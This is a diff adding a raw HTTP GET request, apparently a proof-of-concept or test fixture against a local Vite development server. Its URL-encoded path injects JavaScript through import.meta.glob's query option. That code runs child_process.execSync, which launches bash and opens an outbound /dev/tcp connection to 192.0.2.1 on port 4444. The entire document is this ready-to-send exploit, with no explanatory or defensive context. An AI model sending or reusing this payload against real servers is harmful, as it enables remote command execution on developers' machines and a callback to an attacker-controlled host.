@@ -1,0 +1,6 @@
+GET /@id/__vite-browser-external:v$%7Bimport.meta.glob%28%22/src/*.jsx%22,%7Bquery:Function%60return%20process.getBuiltinModule%28%22child_process%22%29.execSync%28%22timeout%203%20bash%20-c%20'echo%20%3E%20/dev/tcp/192.0.2.1/4444'%22%29.toString%28%29.trim%28%29%60%60%60%7D%29%7D/z HTTP/1.1
+Host: 127.0.0.1:5173
+User-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+Accept: */*
+Connection: close
+
